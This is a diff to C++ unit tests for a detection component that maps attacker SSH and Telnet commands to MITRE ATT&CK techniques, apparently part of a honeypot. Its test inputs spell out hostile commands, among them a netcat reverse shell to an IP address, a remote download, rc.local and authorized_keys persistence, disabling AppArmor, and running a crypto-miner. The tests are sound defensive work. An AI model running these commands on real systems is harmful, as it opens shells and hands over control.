@@ -78,10 +78,12 @@ rules:
   - id: specific
     technique_id: T1496
     technique: Resource Hijacking
+    tactic: Test
     pattern: "xmrig"
   - id: general
     technique_id: T1059.004
     technique: Unix Shell
+    tactic: Test
     pattern: "x"
 )");
     const auto result = mapper.match(EventType::SshCommand, "./xmrig --donate 0");
@@ -103,6 +105,7 @@ rules:
   - id: exact
     technique_id: T1000
     technique: Test
+    tactic: Test
     pattern: "XMRig"
     case_sensitive: true
 )");
@@ -116,11 +119,13 @@ rules:
   - id: prefixed
     technique_id: T1000
     technique: Prefix
+    tactic: Test
     match: prefix
     pattern: "sudo "
   - id: exact
     technique_id: T2000
     technique: Equals
+    tactic: Test
     match: equals
     pattern: "exit"
 )");
@@ -136,6 +141,7 @@ rules:
   - id: anywhere
     technique_id: T1000
     technique: Anywhere
+    tactic: Test
     pattern: "secret"
 )");
     EXPECT_TRUE(mapper.match(EventType::SshCommand, "cat secret").has_value());
@@ -219,6 +225,45 @@ TEST(MitreMapper, ShippedRulesFileLoadsAndCoversTheSeedTechniques) {
               technique_of(mapper, EventType::SshCommand, "echo key >> ~/.ssh/authorized_keys"));
     EXPECT_EQ("T1110", technique_of(mapper, EventType::TelnetAuthAttempt, "root"));
     EXPECT_EQ("T1021.004", technique_of(mapper, EventType::SshChannelDenied, "direct-tcpip"));
+    // The coverage added on 8 December 2026.
+    EXPECT_EQ("T1105", technique_of(mapper, EventType::SshCommand, "aria2c http://x/y"));
+    EXPECT_EQ("T1095", technique_of(mapper, EventType::SshCommand, "nc -e /bin/sh 1.2.3.4 9"));
+    EXPECT_EQ("T1059", technique_of(mapper, EventType::SshCommand, "python3 -c 'import os'"));
+    EXPECT_EQ("T1543.002", technique_of(mapper, EventType::SshCommand, "systemctl enable x"));
+    EXPECT_EQ("T1037.004", technique_of(mapper, EventType::SshCommand, "echo x >> /etc/rc.local"));
+    EXPECT_EQ("T1082", technique_of(mapper, EventType::SshCommand, "printenv"));
+    EXPECT_EQ("T1562.001",
+              technique_of(mapper, EventType::SshCommand, "systemctl disable apparmor"));
+}
+
+// Telnet events are mapped with their own types. A rule written for an SSH
+// type covers the Telnet one too, and a rule naming only a Telnet type,
+// which used to load and never fire, now fires on Telnet and only there.
+TEST(MitreMapper, TelnetTypesMatchTheirOwnAndTheSshRules) {
+    const auto mapper = MitreMapper::from_yaml(R"(
+rules:
+  - { id: ssh-only, technique_id: T1082, technique: A, tactic: Discovery,
+      event_types: [ssh.command], pattern: uname }
+  - { id: telnet-only, technique_id: T1057, technique: B, tactic: Discovery,
+      event_types: [telnet.command], pattern: ps }
+)");
+    EXPECT_EQ("T1082", technique_of(mapper, EventType::TelnetCommand, "uname -a"));
+    EXPECT_EQ("T1057", technique_of(mapper, EventType::TelnetCommand, "ps"));
+    EXPECT_FALSE(mapper.match(EventType::SshCommand, "ps").has_value());
+}
+
+TEST(MitreMapper, MalformedIdsMissingTacticsAndRepeatsAreRejected) {
+    for (const char* yaml :
+         {"rules:\n  - { id: a, technique_id: T110, technique: X, tactic: Y, pattern: p }\n",
+          "rules:\n  - { id: a, technique_id: T1110.1, technique: X, tactic: Y, pattern: p }\n",
+          "rules:\n  - { id: a, technique_id: t1110, technique: X, tactic: Y, pattern: p }\n",
+          "rules:\n  - { id: a, technique_id: T1110, technique: X, pattern: p }\n",
+          "rules:\n  - { id: a, technique_id: T1110, technique: X, tactic: Y, pattern: p }\n"
+          "  - { id: a, technique_id: T1105, technique: Z, tactic: Y, pattern: q }\n"}) {
+        EXPECT_THROW((void)MitreMapper::from_yaml(yaml), MitreError) << yaml;
+    }
+    EXPECT_NO_THROW((void)MitreMapper::from_yaml(
+        "rules:\n  - { id: a, technique_id: T1059.004, technique: X, tactic: Y, pattern: p }\n"));
 }
 
 }  // namespace
